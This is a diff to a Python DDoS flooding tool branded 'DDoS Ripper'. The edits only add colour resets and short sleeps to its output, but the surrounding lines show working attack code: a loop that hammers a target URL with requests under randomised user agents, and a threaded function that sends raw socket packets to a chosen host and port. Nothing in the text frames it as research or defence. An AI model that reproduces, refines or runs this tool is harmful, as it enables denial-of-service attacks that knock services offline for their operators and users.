@@ -4,7 +4,8 @@ from colorama import Fore,init
 
 print(" ____  ____       ____    ____  _                       \n|  _ \\|  _ \\  ___/ ___|  |  _ \\(_)_ __  _ __   ___ _ __ \n| | | | | | |/ _ \\___ \\  | |_) | | '_ \\| '_ \\ / _ \\ '__|\n| |_| | |_| | (_) |__) | |  _ <| | |_) | |_) |  __/ |   \n|____/|____/ \\___/____/  |_| \\_\\_| .__/| .__/ \\___|_|   \n                                 |_|   |_|              \n")
 
-init(autoreset=True)
+init()
+RESET = Fore.RESET
 GREEN = Fore.GREEN
 RED = Fore.RED
 MAGENTA = Fore.MAGENTA
@@ -33,7 +34,7 @@ def bot_rippering(url):
     try:
         while True:
             req = urllib.request.urlopen(urllib.request.Request(url, headers={'User-Agent': random.choice(uagent)}))
-            print(f"{MAGENTA}bot is rippering...")
+            print(f"{MAGENTA}bot is rippering...{RESET}")
             time.sleep(.1)
     except:
         time.sleep(.1)
@@ -46,12 +47,14 @@ def down_it(item):
             s.connect((host,int(port)))
             if s.sendto(packet, (host,int(port))):
                 s.shutdown(1)
-                print(f"{GREEN}{time.ctime(time.time())} <--packet sent! rippering-->")
+                print(f"{GREEN}{time.ctime(time.time())} <--packet sent! rippering-->{RESET}")
             else:
                 s.shutdown(1)
-                print(f"{RED}shut<->down")
+                print(f"{RED}shut<->down{RESET}")
+            time.sleep(.1)
     except:
-        print(f"{RED}no connection! web server maybe down")
+        print(f"{RED}no connection! web server maybe down{RESET}")
+        time.sleep(.1)
 
 def dos():
     while True:
@@ -92,8 +95,8 @@ w = Queue()
 
 if __name__ == "__main__":
     get_parameters()
-    print(f"Hostname/IP: {host} Port: {str(port)} Threads: {thr}")
-    print(f"{BLUE}please wait...")
+    print(f"{GREEN}Hostname/IP: {host} Port: {str(port)} Threads: {thr}{RESET}")
+    print(f"{BLUE}please wait...{RESET}")
     user_agent()
     my_bots()
     time.sleep(5)
@@ -102,7 +105,7 @@ if __name__ == "__main__":
         s.connect((host,int(port)))
         s.settimeout(1)
     except:
-        print(f"{RED}check server ip and port")
+        print(f"{RED}check server ip and port{RESET}")
 
     while True:
         for i in range(int(thr)):
